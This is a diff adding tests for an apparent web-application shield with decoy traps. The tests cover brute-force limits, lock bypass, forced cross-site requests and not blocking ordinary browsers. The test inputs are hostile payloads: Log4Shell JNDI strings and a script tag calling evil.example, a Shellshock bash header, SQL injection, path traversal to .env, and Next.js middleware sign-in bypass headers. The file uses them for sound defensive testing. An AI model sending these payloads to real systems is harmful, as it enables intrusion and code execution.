@@ -294,6 +294,15 @@ test("password guessing is stopped after thirty wrong tries, whatever the site a
   }
 });
 
+test("password guessing on a real WordPress site is stopped too", async () => {
+  const site: Site = (url, r) => (url.pathname === "/wp-login.php" ? page("<form>Wrong password</form>") : SMALL(url, r));
+  const { post, settle } = wall({ site });
+  await settle();
+  const statuses = [];
+  for (let i = 0; i < 31; i++) statuses.push((await post("/wp-login.php", { pwd: `guess${i}` })).status);
+  assert.deepEqual(statuses.slice(29), [200, 429]);
+});
+
 test("signing in properly, or using a busy page, never counts as guessing", async () => {
   const site: Site = (url, r) => {
     if (r.method !== "POST") return SMALL(url, r);
@@ -333,6 +342,15 @@ test("a locked site can be read, but nothing can be sent to it", async () => {
   assert.deepEqual(reached, []);
 });
 
+test("a dot after the site's name doesn't get around a lock, or add a second site", async () => {
+  const it = wall();
+  await it.settle();
+  const token = (await it.keeper.signIn({ ip: "1", agent: "", country: "", network: "" }, true, "https://x"))!;
+  await it.keeper.owner(token, "1", { do: "lock", host: "shop.example" });
+  assert.equal((await it.post("https://shop.example./contact")).status, 503);
+  assert.deepEqual(it.report().sites.map((site) => site.host), ["shop.example"]);
+});
+
 test("an address the owner wants left alone is passed on whatever it holds", async () => {
   const site: Site = async (url, r) => (url.pathname.startsWith("/hooks/") ? new Response(await r.text()) : SMALL(url, r));
   const it = wall({ site });
@@ -358,12 +376,111 @@ test("visitors on http are sent to https, once it's known to work", async () => 
 
 test("addresses that other services rely on are never touched", async () => {
   const { visit, reached } = wall({ site: () => page("theirs"), store: { enter: never, site: never } });
-  for (const path of ["/.well-known/acme-challenge/x'--", "/cdn-cgi/trace"]) {
+  for (const path of ["/.well-known/acme-challenge/LoqXcYV8q5ONbJQxbmR7SCTNo3tiAXDfowyjxAjEuX0", "/cdn-cgi/trace"]) {
     const response = await visit(path);
     assert.equal(await response.text(), "theirs");
     assert.equal(response.headers.has("strict-transport-security"), false);
   }
   assert.equal(reached.length, 2);
+});
+
+test("an attack can't hide in robots.txt, or among the addresses that other services rely on", async () => {
+  const { visit, settle, reached } = wall();
+  await settle();
+  for (const path of ["/robots.txt?x=1'+or+1=1", "/.well-known/x?id=1'+or+1=1", "/.well-known/..%2f..%2fsecret"]) {
+    assert.equal((await visit(path, { from: THIEF })).status, 403, path);
+  }
+  assert.match(await (await visit("/.well-known/..%2f.env", { from: THIEF })).text(), /ik_prod_/);
+  assert.deepEqual(reached, []);
+});
+
+test("an attack in a header, aimed at the site's log or its owner, never reaches the site", async () => {
+  const { visit, settle, reached, report } = wall();
+  await settle();
+  const headers: Record<string, string>[] = [
+    { "user-agent": "${jndi:ldap://evil.example/a}" },
+    { "x-api-version": "${${::-j}ndi:rmi://evil.example/a}" },
+    { referer: `https://a.example/"><script src=//evil.example/x.js></script>` },
+    { "user-agent": "() { :;}; /bin/bash -c id" },
+  ];
+  for (const each of headers) assert.equal((await visit("/", { from: THIEF, headers: each })).status, 403, JSON.stringify(each));
+  assert.deepEqual(reached, []);
+  assert.equal(report().intruders[0].trail[0].note, "Tried a command attack on /");
+});
+
+test("headers that only servers use among themselves can't be used to get past a sign-in", async () => {
+  const { visit, settle, reached, report } = wall();
+  await settle();
+  const headers: Record<string, string>[] = [{ "x-middleware-subrequest": "middleware:middleware" }, { "x-original-url": "/members" }, { "x-rewrite-url": "/members" }];
+  for (const each of headers) assert.equal((await visit("/", { from: THIEF, headers: each })).status, 403, JSON.stringify(each));
+  assert.deepEqual(reached, []);
+  assert.equal(report().intruders[0].trail[0].note, "Tried a sign-in bypass on /");
+  // Next.js sets the first one itself when a site's own code asks for something.
+  assert.equal((await visit("/", { headers: { "x-middleware-subrequest": "middleware", "user-agent": "Next.js Middleware" } })).status, 200);
+});
+
+test("no ordinary browser or program is turned away for what it says about itself", async () => {
+  const { visit, settle } = wall();
+  await settle();
+  const headers: Record<string, string>[] = [
+    { "user-agent": "Mozilla/5.0 (Linux; U; Android 9; id; CPH1923 Build/PPR1) AppleWebKit/537.36 (KHTML, like Gecko) UCBrowser/13.4 Mobile Safari/537.36" },
+    { "sec-ch-ua": `"Not)A;Brand";v="8", "Chromium";v="138"`, "accept": "text/html,application/xhtml+xml;q=0.9,*/*;q=0.8" },
+    { "next-router-state-tree": "%5B%22%22%2C%7B%22children%22%3A%5B%22or%22%2C%7B%7D%5D%7D%2Cnull%2Cnull%2Ctrue%5D", "if-none-match": `W/"a", "b"` },
+    { cookie: `prefs={"a":"' or 1=1"}; note=<script>x</script>`, referer: "https://shop.example/?q=it's" },
+    { "user-agent": "" },
+  ];
+  for (const each of headers) assert.equal((await visit("/", { headers: each })).status, 200, JSON.stringify(each));
+});
+
+// What browsers add when a page, and not the visitor, asked for something.
+const FORCED = {
+  "a picture on another site": { "sec-fetch-site": "cross-site", "sec-fetch-mode": "no-cors", "sec-fetch-dest": "image" },
+  "a script on another site": { "sec-fetch-site": "cross-site", "sec-fetch-mode": "no-cors", "sec-fetch-dest": "empty" },
+  "a picture in a comment on the site itself": { "sec-fetch-site": "same-origin", "sec-fetch-mode": "no-cors", "sec-fetch-dest": "image" },
+};
+for (const [how, headers] of Object.entries(FORCED)) {
+  test(`${how} can't get a visitor blocked`, async () => {
+    const { visit, post, settle, report } = wall();
+    await settle();
+    for (const path of ["/.env", "/.env", "/.git/config", "/admin", "/api/internal/customers", "/wp-login.php", "/shell.php"]) {
+      assert.equal(await (await visit(path, { headers })).text(), "Nothing here", path);
+    }
+    for (let i = 0; i < 3; i++) assert.equal((await visit("/?q=<script>alert(1)</script>", { headers })).status, 403);
+    assert.deepEqual(report().intruders, []);
+    assert.equal((await post("/contact")).status, 200);
+  });
+}
+
+test("a page on another site can't sign a visitor in to the trap, or lure them into an attack", async () => {
+  const { visit, post, settle, report } = wall();
+  await settle();
+  const headers = { "sec-fetch-site": "cross-site", "sec-fetch-mode": "navigate", "sec-fetch-dest": "document" };
+  assert.equal((await post("/admin", { username: "admin", password: "password" }, { headers })).status, 404);
+  assert.equal((await visit("/?q=<script>alert(1)</script>", { headers })).status, 403);
+  assert.deepEqual(report().intruders, []);
+});
+
+test("someone who follows a link to a decoy, such as the one on the owner's page, does see the trap", async () => {
+  const { visit, settle, report } = wall();
+  await settle();
+  const headers = { "sec-fetch-site": "cross-site", "sec-fetch-mode": "navigate", "sec-fetch-dest": "document", "sec-fetch-user": "?1" };
+  assert.match(await (await visit("/.env", { headers })).text(), /ik_prod_/);
+  assert.equal(report().intruders.length, 1);
+});
+
+test("a private file that isn't there gets the same answer as without a shield", async () => {
+  const site: Site = (url) => (url.pathname === "/" ? page("home") : page(`Cannot GET ${url.pathname}`, 404));
+  const { visit, settle, report } = wall({ site });
+  await settle();
+  assert.equal(await (await visit("/.git/config", { from: THIEF })).text(), "Cannot GET /.git/config");
+  assert.equal(report().intruders[0].trail[0].note, "Looked for /.git/config");
+});
+
+test("a site can offer a download called data.zip", async () => {
+  const site: Site = (url, r) => (url.pathname === "/data.zip" ? new Response("PK") : SMALL(url, r));
+  const { visit, settle } = wall({ site });
+  await settle();
+  assert.equal(await (await visit("/data.zip")).text(), "PK");
 });
 
 test("robots.txt lists the decoys", async () => {
@@ -378,6 +495,18 @@ test("a flood of suspicious requests is turned away, while pages stay open", asy
   assert.equal((await visit("/")).status, 200);
   assert.equal((await post("/contact")).status, 429);
   assert.equal((await visit("/.env")).status, 429);
+});
+
+test("a busy service the owner lets through is never too fast", async () => {
+  let success = true;
+  const it = wall({ env: { SHIELD_LIMIT: { limit: async () => ({ success }) } }, site: () => page("ok") });
+  await it.settle();
+  const token = (await it.keeper.signIn({ ip: "1", agent: "", country: "", network: "" }, true, "https://x"))!;
+  await it.keeper.owner(token, "1", { do: "leave_alone", host: "shop.example", list: "/hooks/*" });
+  assert.equal((await it.post("/hooks/pay")).status, 200);
+  success = false;
+  assert.equal((await it.post("/hooks/pay")).status, 200);
+  assert.equal((await it.post("/contact")).status, 429);
 });
 
 for (const [state, broken] of [["gives an error", never], ["never answers", () => new Promise<never>(() => {})]] as const) {
